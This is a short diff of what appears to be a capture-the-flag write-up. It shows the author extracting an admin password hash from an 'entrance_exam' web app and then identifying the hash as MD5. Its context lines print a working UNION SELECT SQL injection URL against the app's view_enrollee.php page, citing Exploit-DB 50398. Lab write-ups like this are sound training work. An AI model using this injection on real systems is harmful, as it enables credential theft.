@@ -39,6 +39,9 @@ Exploit [50398](https://www.exploit-db.com/exploits/50398) should give out the a
 Using the SQL injection `https://10.0.5.31/entrance_exam/admin/view_enrollee.php?id=1'+UNION+SELECT+1,2,3,4,5,6,password,username,9,10,11,12,13,14,15+FROM+admin_list;` displayed the hashed admin password
 ![Screenshot 2024-10-31 000123](https://github.com/user-attachments/assets/1938584e-8b70-49fc-a87a-f3b2dda77dcc)
 
+The hash looked like md5. Ran hash-identifier to check.
+![image](https://github.com/user-attachments/assets/bbd28a69-db46-415a-879b-3a35e167c283)
+
 
 ### User Flag
 
